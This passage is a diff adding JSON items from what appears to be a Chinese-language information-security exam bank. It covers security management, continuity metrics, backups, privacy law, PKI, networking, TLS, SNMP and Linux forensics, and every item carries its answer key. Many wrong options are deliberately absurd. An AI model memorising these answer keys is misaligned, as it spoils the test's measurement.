+        "text": "資訊安全事件（Event）是指系統或網路被識別出的狀態變化現象（未必已造成損害）；資訊安全事故（Incident）則是指有顯著機率危害營運及威脅資訊安全之單一或一連串非所欲事件，需要啟動正式事故回應程序"
+      },
+      {
+        "key": "C",
+        "text": "資訊安全事故是指正常員工每天早上準時打卡上班"
+      },
+      {
+        "key": "D",
+        "text": "只有硬體被偷走才算事件，駭客入侵資料庫不算事故"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 33
+  },
+  {
+    "id": "infosec_1_34",
+    "globalIndex": 34,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 34,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某企業為了主動誘捕外部駭客、觀察最新攻擊手法與收集惡意程式樣本，在網路隔離區故意部署了一台看似存有財務資料且刻意保留系統漏洞的誘餌伺服器，這項防禦技術稱為什麼？",
+    "options": [
+      {
+        "key": "A",
+        "text": "網頁應用防火牆（WAF）"
+      },
+      {
+        "key": "B",
+        "text": "蜜罐（Honeypot）"
+      },
+      {
+        "key": "C",
+        "text": "負載平衡器（Load Balancer）"
+      },
+      {
+        "key": "D",
+        "text": "單一登入伺服器（SSO）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 34
+  },
+  {
+    "id": "infosec_1_35",
+    "globalIndex": 35,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 35,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "企業在規劃異地備援中心（Disaster Recovery Site）時，若要求關鍵金融交易系統在發生地震或機房火災時必須「立即無縫接管服務且資料零遺失（接近零 RTO 與零 RPO）」，應建置哪一種類型的備援中心？",
+    "options": [
+      {
+        "key": "A",
+        "text": "冷備援中心（Cold Site）"
+      },
+      {
+        "key": "B",
+        "text": "暖備援中心（Warm Site）"
+      },
+      {
+        "key": "C",
+        "text": "熱備援中心（Hot Site）"
+      },
+      {
+        "key": "D",
+        "text": "行動辦公車（Mobile Office）"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 35
+  },
+  {
+    "id": "infosec_1_36",
+    "globalIndex": 36,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 36,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在營運持續管理（BCM）的核心指標中，若某電商結帳系統的「回復時間目標（RTO）」設定為 `2 小時`，「回復點目標（RPO）」設定為 `15 分鐘`，下列解讀何者完全正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "系統當機後最多可容許遺失 2 小時的交易資料，且必須在 15 分鐘內修好系統"
+      },
+      {
+        "key": "B",
+        "text": "災難發生後系統服務必須在 `2 小時內` 恢復正常運作（容許最大停機時間），且系統資料備份間隔不可超過 `15 分鐘`（最多容許遺失災前 15 分鐘內的資料）"
+      },
+      {
+        "key": "C",
+        "text": "RTO 越低代表備援建置成本越便宜"
+      },
+      {
+        "key": "D",
+        "text": "RPO 衡量的是公司員工每天午休的時間長度"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 36
+  },
+  {
+    "id": "infosec_1_37",
+    "globalIndex": 37,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 37,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在進行「營運衝擊分析（BIA, Business Impact Analysis）」時，識別出當某關鍵業務流程中斷超過 `24 小時` 後，企業將面臨無法挽回的客戶流失與法規重罰，這 `24 小時` 在營運持續管理中稱為什麼指標？",
+    "options": [
+      {
+        "key": "A",
+        "text": "平均修復時間（MTTR）"
+      },
+      {
+        "key": "B",
+        "text": "最大可容忍中斷時間（MTPD, Maximum Tolerable Period of Disruption）"
+      },
+      {
+        "key": "C",
+        "text": "密碼有效期限（Password Age）"
+      },
+      {
+        "key": "D",
+        "text": "網路封包存活時間（TTL）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 37
+  },
+  {
+    "id": "infosec_1_38",
+    "globalIndex": 38,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 38,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某公司制定資料備份排程：每週日晚上執行一次「完整備份（Full Backup）」，週一至週六每天晚上僅備份「自上週日完整備份以來所有新增或異動的檔案」。若系統在週四早上發生嚴重硬碟損毀，管理員需要還原哪幾份備份即可恢復至週三晚上的最新狀態？",
+    "options": [
+      {
+        "key": "A",
+        "text": "僅需還原「週日的完整備份」加上「週三晚上的備份」共 2 份檔案即可（此為差異備份 Differential Backup）"
+      },
+      {
+        "key": "B",
+        "text": "必須依序還原週日、週一、週二、週三共 4 份備份檔案"
+      },
+      {
+        "key": "C",
+        "text": "只需還原週三晚上的備份 1 份即可"
+      },
+      {
+        "key": "D",
+        "text": "必須等下週日重新執行完整備份才能還原"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 38
+  },
+  {
+    "id": "infosec_1_39",
+    "globalIndex": 39,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 39,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "為了驗證企業所撰寫的「營運持續計畫（BCP）」與「災難復原計畫（DRP）」在真實緊急狀況下是否確實有效可行，組織最應該採取下列哪一項措施？",
+    "options": [
+      {
+        "key": "A",
+        "text": "將厚達 300 頁的計畫書鎖在總經理室保險箱中永不開啟"
+      },
+      {
+        "key": "B",
+        "text": "定期規劃並執行「營運持續演練（如桌面推演、模擬測試或平行切換測試）」，並依據演練發現的缺失修訂計畫"
+      },
+      {
+        "key": "C",
+        "text": "僅指派一位新進實習生負責每年重新排版計畫書封面"
+      },
+      {
+        "key": "D",
+        "text": "祈禱企業所在地永遠不會發生任何地震、停電或網路中斷"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 39
+  },
+  {
+    "id": "infosec_1_40",
+    "globalIndex": 40,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 40,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「資訊安全管理系統（ISMS）」導入帶給組織的「內部效益」與「外部效益」區分，下列哪一項屬於「外部效益」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "提升內部員工資安意識與標準化作業流程，減少日常人為作業偏差"
+      },
+      {
+        "key": "B",
+        "text": "增進客戶、供應商及合作夥伴對企業的信心，提升商業競爭力並減少不同客戶重複到廠進行資安稽核的人力物力浪費"
+      },
+      {
+        "key": "C",
+        "text": "強化內部IT團隊的技術知識累積與經驗傳承"
+      },
+      {
+        "key": "D",
+        "text": "降低公司內部日常營運的資安事故損失"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 40
+  },
+  {
+    "id": "infosec_1_41",
+    "globalIndex": 41,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 41,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某企業在規劃核心資料庫的可用性SLA 時，約定服務時間為每月 `720 小時`，實際監控發現該月因系統異常維護共停機 `3.6 小時`。請問該系統該月份的可用性百分比為多少？",
+    "options": [
+      {
+        "key": "A",
+        "text": "`99.5%`"
+      },
+      {
+        "key": "B",
+        "text": "`99.9%`"
+      },
+      {
+        "key": "C",
+        "text": "`95.0%`"
+      },
+      {
+        "key": "D",
+        "text": "`99.99%`"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 41
+  },
+  {
+    "id": "infosec_1_42",
+    "globalIndex": 42,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 42,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "依據我國《個人資料保護法施行細則》第 12 條規定，機關為防止個人資料被竊取、竄改、毀損、滅失或洩漏所採取的「適當安全維護措施」，下列哪一項「不」在條文建議的 11 項措施範疇內？",
+    "options": [
+      {
+        "key": "A",
+        "text": "界定個人資料之範圍與個人資料之風險評估及管理機制"
+      },
+      {
+        "key": "B",
+        "text": "事故之預防、通報及應變機制，以及使用紀錄、軌跡資料及證據保存"
+      },
+      {
+        "key": "C",
+        "text": "認知宣導及教育訓練與資料安全稽核機制"
+      },
+      {
+        "key": "D",
+        "text": "將所有客戶個人資料與消費習慣公開上傳至免費雲端論壇供大眾自由下載分析"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 42
+  },
+  {
+    "id": "infosec_1_43",
+    "globalIndex": 43,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 43,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在自然人憑證與公開金鑰基礎建設（PKI）的實務應用中，下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "自然人憑證具有效期限，到期前必須依規定辦理展期或換發，並非申請一次永久有效"
+      },
+      {
+        "key": "B",
+        "text": "數位憑證（Public Key Certificate）是由受信任的憑證認證機構（CA）以自身私鑰數位簽章核發，用以證明某把公開金鑰確實屬於特定持有者身分"
+      },
+      {
+        "key": "C",
+        "text": "使用自然人憑證進行線上報稅或電子公文簽署具備法律效力與不可否認性"
+      },
+      {
+        "key": "D",
+        "text": "若使用者私密金鑰遺失或遭駭客竊取，仍可繼續安心使用該憑證直到效期自然屆滿為止"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 43
+  },
+  {
+    "id": "infosec_1_44",
+    "globalIndex": 44,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 44,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「使用者密碼管理政策」的國際安全最佳實踐（參考 NIST SP 800-63B 與學習指引），下列敘述何者「錯誤」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "系統在儲存使用者密碼時，絕不可用明文（Plaintext）或可逆加密儲存，而應使用不可逆的強雜湊函數（如 SHA-256 搭配加鹽與金鑰延伸）儲存"
+      },
+      {
+        "key": "B",
+        "text": "在螢幕輸入密碼時應以星號或圓點遮罩（Mask）顯示，防止旁人肩窺（Shoulder Surfing）"
+      },
+      {
+        "key": "C",
+        "text": "密碼在網路傳輸過程中必須透過 TLS/HTTPS 等加密通道傳送，嚴禁以 HTTP 明文傳送"
+      },
+      {
+        "key": "D",
+        "text": "系統管理員協助忘記密碼員工，應該在後台資料庫保留一份所有員工密碼的明文查詢清單"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 44
+  },
+  {
+    "id": "infosec_1_45",
+    "globalIndex": 45,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 45,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某醫院資訊系統在儲存網頁使用者的「下次自動登入」持久化 Cookie（Persistent Cookie）時，若未經加密就直接將病患帳號與身分證字號寫入用戶端 Cookie 檔案中，最可能違反哪一項安全與法規要求？",
+    "options": [
+      {
+        "key": "A",
+        "text": "違反《個人資料保護法》安全維護義務，且攻擊者若透過 XSS 攻擊或共用電腦即可直接竊取 Cookie 中的明文個資冒用身分"
+      },
+      {
+        "key": "B",
+        "text": "違反無線網路頻寬分配協定"
+      },
+      {
+        "key": "C",
+        "text": "違反印表機碳粉環保回收規定"
+      },
+      {
+        "key": "D",
+        "text": "僅會導致網頁字體變小，無任何資安風險"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 45
+  },
+  {
+    "id": "infosec_1_46",
+    "globalIndex": 46,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 46,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在資訊安全稽核執行過程中，稽核人員透過訪談系統管理員、檢視防火牆規則設定檔以及抽查帳號權限申請單所蒐集到的客觀紀錄稱為「稽核證據（Audit Evidence）」；那麼「將所蒐集的稽核證據對照稽核準則（如 ISO 27001 條文或公司資安政策）進行比對評估後得出的結論」稱為什麼？",
+    "options": [
+      {
+        "key": "A",
+        "text": "稽核發現（Audit Findings）"
+      },
+      {
+        "key": "B",
+        "text": "風險接受準則（Risk Acceptance Criteria）"
+      },
+      {
+        "key": "C",
+        "text": "營運衝擊分析（BIA）"
+      },
+      {
+        "key": "D",
+        "text": "社交工程演練（Social Engineering Drill）"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 46
+  },
+  {
+    "id": "infosec_1_47",
+    "globalIndex": 47,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 47,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「經濟合作暨發展組織（OECD）」所制定的隱私權與個人資料跨境流通指導綱領八大原則，下列哪一項「不」屬於 OECD 個資保護原則？",
+    "options": [
+      {
+        "key": "A",
+        "text": "限制蒐集原則（Collection Limitation）與目的明確化原則（Purpose Specification Principle）"
+      },
+      {
+        "key": "B",
+        "text": "安全保障原則（Security Safeguards Principle）與公開原則（Openness Principle）"
+      },
+      {
+        "key": "C",
+        "text": "個人參與原則（Individual Participation Principle）與當責原則（Accountability Principle）"
+      },
+      {
+        "key": "D",
+        "text": "無限制商業分享原則（Unrestricted Commercial Sharing Principle）"
+      }
+    ],
+    "answer": "D",
+    "images": [],
+    "page": 47
+  },
+  {
+    "id": "infosec_1_48",
+    "globalIndex": 48,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 48,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某科技公司將核心客戶資料庫外包給雲端服務廠商代管，並簽訂了嚴謹的委外服務合約與資安保密協議。若該雲端廠商因管理疏失發生客戶個資外洩事件，依據我國《個人資料保護法》精神，委託企業的法律責任為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "只要外包給第三方廠商，委託企業就自動免除所有個資法法律與監督責任"
+      },
+      {
+        "key": "B",
+        "text": "委託企業仍負有選任與監督受託者（廠商）採取適當安全措施的法定義務，若未盡監督之責仍須承擔相應法律責任"
+      },
+      {
+        "key": "C",
+        "text": "只能由受影響的客戶自行向國外駭客提告求償，企業完全無需負責"
+      },
+      {
+        "key": "D",
+        "text": "僅需口頭向客戶道歉即可結案，無需向主管機關通報"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 48
+  },
+  {
+    "id": "infosec_1_49",
+    "globalIndex": 49,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 49,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 ITIL 事故管理流程（Incident Management Process）中，當第一線服務台（Service Desk）分析人員在進行初期診斷後，發現該資安異常事件超出其技術能力範圍或已超過一線解決目標時間時，應立即執行哪一個標準步驟？",
+    "options": [
+      {
+        "key": "A",
+        "text": "事故的關閉（Incident Closure）"
+      },
+      {
+        "key": "B",
+        "text": "事故提升 / 升級（Incident Escalation），案件轉交給二線資安應變小組或專業技術團隊支援"
+      },
+      {
+        "key": "C",
+        "text": "直接刪除該張事故紀錄工單假裝沒發生過"
+      },
+      {
+        "key": "D",
+        "text": "停止記錄所有後續處理活動"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 49
+  },
+  {
+    "id": "infosec_1_50",
+    "globalIndex": 50,
+    "examId": "infosec",
+    "section": 1,
+    "sectionName": "平時考1：資訊安全管理概論",
+    "number": 50,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "總結來說，資訊安全管理制度（ISMS）的推動之所以強調「自上而下（Top-Down）」且必須獲得「最高管理階層的承諾與支持」，最根本的原因為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "因為資訊安全涉及全組織跨部門流程變革、預算資源分配、法規遵循當責以及全體員工資安文化建立，唯有高階管理層設定與營運目標一致的政策方向並提供資源支持，才能有效落實"
+      },
+      {
+        "key": "B",
+        "text": "因為只有總經理一個人會操作防火牆指令"
+      },
+      {
+        "key": "C",
+        "text": "因為基層資訊工程師不需要懂任何資訊安全知識"
+      },
+      {
+        "key": "D",
+        "text": "因為 ISO 27001 規定由最高管理階層親自擔任唯一的內部稽核員"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 50
+  },
+  {
+    "id": "infosec_2_51",
+    "globalIndex": 51,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 51,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在網路安全攻擊類型與資訊安全三要素的對應關係中，若攻擊者在網路傳輸過程中中途攔截並惡意修改了電子匯款封包中的收款帳號與金額，這種「篡改（Modification）」行為主要破壞了哪一項特性？",
+    "options": [
+      {
+        "key": "A",
+        "text": "機密性（Confidentiality）"
+      },
+      {
+        "key": "B",
+        "text": "完整性（Integrity）"
+      },
+      {
+        "key": "C",
+        "text": "可用性（Availability）"
+      },
+      {
+        "key": "D",
+        "text": "實體環境安全"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 51
+  },
+  {
+    "id": "infosec_2_52",
+    "globalIndex": 52,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 52,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 OSI 七層網路參考模型與 TCP/IP 四層通訊協定架構的對應關係中，TCP/IP 的「應用層（Application Layer）」整合了 OSI 參考模型的哪三層功能？",
+    "options": [
+      {
+        "key": "A",
+        "text": "實體層、資料連結層、網路層"
+      },
+      {
+        "key": "B",
+        "text": "網路層、傳輸層、會議層"
+      },
+      {
+        "key": "C",
+        "text": "會議層、表達層、應用層"
+      },
+      {
+        "key": "D",
+        "text": "傳輸層、會議層、表達層"
+      }
+    ],
+    "answer": "C",
+    "images": [],
+    "page": 52
+  },
+  {
+    "id": "infosec_2_53",
+    "globalIndex": 53,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 53,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "下列哪一種常見的網際網路基礎應用服務，在運作時會同時使用到「UDP（Port 53，用於一般快速網域名稱解析查詢）」與「TCP（Port 53，用於區域傳輸 Zone Transfer 或大型回應封包）」兩種傳輸層協定？",
+    "options": [
+      {
+        "key": "A",
+        "text": "SMTP（簡單郵件傳輸協定）"
+      },
+      {
+        "key": "B",
+        "text": "DNS（網域名稱系統）"
+      },
+      {
+        "key": "C",
+        "text": "Telnet（遠端終端機協定）"
+      },
+      {
+        "key": "D",
+        "text": "ICMP（網際網路控制訊息協定）"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 53
+  },
+  {
+    "id": "infosec_2_54",
+    "globalIndex": 54,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 54,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "乙太網路交換器（Layer 2 Switch）在收到一個資料訊框（Frame）時，若查詢內部的「MAC 位址轉發表（MAC Address Table）」後發現「目的 MAC 位址不在表格內」，交換器預設會採取哪一種轉發行為？",
+    "options": [
+      {
+        "key": "A",
+        "text": "直接丟棄（Drop）該封包並發出警報導致斷線"
+      },
+      {
+        "key": "B",
+        "text": "將該訊框溢送 / 泛洪（Flooding）轉發至除了來源連接埠以外的所有其他連接埠"
+      },
+      {
+        "key": "C",
+        "text": "自動將該訊框轉換為加密 VPN 封包"
+      },
+      {
+        "key": "D",
+        "text": "將該訊框傳送回原本的發送端主機"
+      }
+    ],
+    "answer": "B",
+    "images": [],
+    "page": 54
+  },
+  {
+    "id": "infosec_2_55",
+    "globalIndex": 55,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 55,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "哪一組 IPv4 位址屬於 RFC 1918 定義的「私有網路位址（Private IP Address）」，無法直接在網際網路（Internet）上進行公開路由，必須透過網路位址轉換（NAT）才能連外？",
+    "options": [
+      {
+        "key": "A",
+        "text": "`10.10.10.10`、`172.16.5.20`、`192.168.1.100`"
+      },
+      {
+        "key": "B",
+        "text": "`8.8.8.8`、`1.1.1.1`、`9.9.9.9`"
+      },
+      {
+        "key": "C",
+        "text": "`140.112.1.1`、`168.95.1.1`、`203.66.1.1`"
+      },
+      {
+        "key": "D",
+        "text": "`172.32.0.1`、`192.169.1.1`、`11.0.0.1`"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 55
+  },
+  {
+    "id": "infosec_2_56",
+    "globalIndex": 56,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 56,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 TCP 三向交握（Three-Way Handshake）建立連線的標準過程中，客戶端（Client）與伺服器端（Server）交換控制旗標（Flags）的正確順序為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "Client 送出 `SYN` → Server 回覆 `SYN + ACK` → Client 送出 `ACK`"
+      },
+      {
+        "key": "B",
+        "text": "Client 送出 `ACK` → Server 回覆 `SYN` → Client 送出 `FIN`"
+      },
+      {
+        "key": "C",
+        "text": "Client 送出 `SYN + ACK` → Server 回覆 `SYN` → Client 送出 `RST`"
+      },
+      {
+        "key": "D",
+        "text": "Client 送出 `FIN` → Server 回覆 `FIN + ACK` → Client 送出 `ACK`"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 56
+  },
+  {
+    "id": "infosec_2_57",
+    "globalIndex": 57,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 57,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「入侵偵測系統（IDS）」與「入侵預防系統（IPS）」在網路防禦架構中的核心差異，下列敘述何者正確？",
+    "options": [
+      {
+        "key": "A",
+        "text": "IDS 通常以旁路監聽（Out-of-Band / TAP / Mirror Port）方式部署，偵測到可疑攻擊流量時發出告警通知管理員，但無法直接阻斷連線；IPS 則串接在網路主要路徑上（In-Line），能即時主動攔截、丟棄惡意封包並阻斷攻擊"
+      },
+      {
+        "key": "B",
+        "text": "IPS 只能紀錄日誌發出警報，絕對無法阻斷任何封包；IDS 才能主動阻斷攻擊"
+      },
+      {
+        "key": "C",
+        "text": "只要安裝了網路型 IDS，就能百分之百阻擋所有零時差攻擊與社交工程釣魚信件"
+      },
+      {
+        "key": "D",
+        "text": "網路流量過高時完全不會影響 IDS 的封包檢測準確度"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 57
+  },
+  {
+    "id": "infosec_2_58",
+    "globalIndex": 58,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 58,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "企業將對外提供服務的全球資訊網伺服器（Web Server）與對外郵件伺服器放置在防火牆的「非軍事區（DMZ, Demilitarized Zone）」，而非直接放在內部核心網路中，最主要的安全設計目的為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "即使對外服務主機遭到外部駭客攻陷，也能透過防火牆網段隔離限制攻擊者直接長驅直入內部核心資料庫與員工內網，落實縱深防禦"
+      },
+      {
+        "key": "B",
+        "text": "讓外部任何人無需通過任何防火牆檢查就能直接存取公司內部財務主機"
+      },
+      {
+        "key": "C",
+        "text": "加快公司內部員工下載高畫質電影的速度"
+      },
+      {
+        "key": "D",
+        "text": "減少防火牆規則設定的數量至零條"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 58
+  },
+  {
+    "id": "infosec_2_59",
+    "globalIndex": 59,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 59,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於「IPSec（Internet Protocol Security）」虛擬私人網路通訊協定的運作模式與加密保護範圍，下列敘述何者「正確」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "IPSec 運作於 OSI 網路層（Layer 3），提供資料機密性、完整性與來源認證；在「傳輸模式（Transport Mode）」下僅加密 IP 封包的資料負載（Payload）而保留原始 IP 標頭，在「通道模式（Tunnel Mode）」下則將整個原始 IP 封包加密並加上新的外層 IP 標頭"
+      },
+      {
+        "key": "B",
+        "text": "IPSec 運作於應用層（Layer 7），只能用於保護網頁瀏覽器的 HTTP 流量"
+      },
+      {
+        "key": "C",
+        "text": "所有 VPN 協定預設都具備最強加密，即使未啟用加密的 VPN 通道也絕對不會被竊聽"
+      },
+      {
+        "key": "D",
+        "text": "IPSec 只能用於區域網路內部，無法跨越公眾網際網路連線"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 59
+  },
+  {
+    "id": "infosec_2_60",
+    "globalIndex": 60,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 60,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "關於網頁傳輸安全協定「SSL / TLS」的演進與現況，下列敘述何者「正確」？",
+    "options": [
+      {
+        "key": "A",
+        "text": "TLS（Transport Layer Security）是 SSL（Secure Sockets Layer）的標準化後續版本；舊版 SSL 3.0 及 TLS 1.0/1.1 因存在已知密碼學弱點（如 POODLE、BEAST 攻擊）已遭淘汰停用，目前業界主流安全標準為 TLS 1.2 與最新的 TLS 1.3"
+      },
+      {
+        "key": "B",
+        "text": "目前全球瀏覽器最推薦使用的最新安全標準是 SSL 2.0 與 TLS 3.0"
+      },
+      {
+        "key": "C",
+        "text": "HTTPS 協定是將 HTTP 協定與 IPSec 協定結合在一起"
+      },
+      {
+        "key": "D",
+        "text": "TLS 僅在應用層運作，完全不提供伺服器端數位憑證驗證功能"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 60
+  },
+  {
+    "id": "infosec_2_61",
+    "globalIndex": 61,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 61,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "某網頁登入畫面在帳號密碼欄位下方要求使用者辨識並輸入一張扭曲變形的英數字圖片驗證碼（CAPTCHA），此機制最主要用於防禦下列哪一類自動化攻擊？",
+    "options": [
+      {
+        "key": "A",
+        "text": "區分真實人類操作與自動化機器人程式，有效減緩自動化帳號暴力破解（Brute Force）、憑證填充（Credential Stuffing）及跨站請求偽造（CSRF）等自動化濫用行為"
+      },
+      {
+        "key": "B",
+        "text": "防禦資料庫底層的 SQL 資料隱碼攻擊（SQL Injection）"
+      },
+      {
+        "key": "C",
+        "text": "防禦作業系統核心的緩衝區溢位（Buffer Overflow）"
+      },
+      {
+        "key": "D",
+        "text": "防止企業機房發生實體火災與跳電"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 61
+  },
+  {
+    "id": "infosec_2_62",
+    "globalIndex": 62,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 62,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "網路管理員使用「簡單網路管理協定（SNMP）」監控企業路由器與交換器狀態時，若仍沿用舊版 `SNMPv1` 或 `SNMPv2c` 並使用預設社群字串（Community String，如 `public` / `private`），最可能面臨什麼安全風險？",
+    "options": [
+      {
+        "key": "A",
+        "text": "SNMPv1/v2c 缺乏傳輸加密與強身分驗證（社群字串以明文在網路上傳輸），攻擊者可透過封包監聽竊取預設字串，進而讀取全網設備組態情報甚至遠端竄改路由器設定；應升級採用具備認證與加密功能的 `SNMPv3`"
+      },
+      {
+        "key": "B",
+        "text": "導致所有交換器自動升級成無線基地台"
+      },
+      {
+        "key": "C",
+        "text": "使網路線傳輸速度加快十倍"
+      },
+      {
+        "key": "D",
+        "text": "完全不會有任何安全風險，因為 `public` 是最高機密密碼"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 62
+  },
+  {
+    "id": "infosec_2_63",
+    "globalIndex": 63,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 63,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在作業系統安全管理中，企業為集中管理數千台 Windows 網域電腦的使用者帳號、密碼原則、USB 隨身碟禁用限制與螢幕自動鎖定設定，最常運用 Windows Server Active Directory（AD）的哪一項核心功能，並搭配哪一種目錄存取協定？",
+    "options": [
+      {
+        "key": "A",
+        "text": "群組原則（Group Policy Object, GPO）搭配輕量型目錄存取協定（LDAP）"
+      },
+      {
+        "key": "B",
+        "text": "磁碟重組工具（Disk Defragmenter）搭配 SMTP 協定"
+      },
+      {
+        "key": "C",
+        "text": "小畫家軟體（MS Paint）搭配 FTP 協定"
+      },
+      {
+        "key": "D",
+        "text": "瀏覽器無痕模式搭配 ICMP 協定"
+      }
+    ],
+    "answer": "A",
+    "images": [],
+    "page": 63
+  },
+  {
+    "id": "infosec_2_64",
+    "globalIndex": 64,
+    "examId": "infosec",
+    "section": 2,
+    "sectionName": "平時考2：資訊安全技術概論",
+    "number": 64,
+    "type": "single",
+    "typeLabel": "單選題",
+    "question": "在 Linux 作業系統進行資安事件鑑識調查時，調查人員執行指令 `cat ~/.bash_history` 的主要目的為何？",
+    "options": [
+      {
+        "key": "A",
+        "text": "列出系統中所有正在執行的背景處理程序（Processes）"
+      },
+      {
+        "key": "B",
+        "text": "檢視該使用者帳號過去曾經在 Bash 終端機執行過的歷史指令紀錄，追蹤入侵者或管理員的操作軌跡"
+      },
+      {
+        "key": "C",
+        "text": "顯示目前所有網路連接埠（Ports）的監聽狀態"
+      },
+      {
+        "key": "D",
+        "text": "永久刪除系統中所有使用者的帳號密碼"
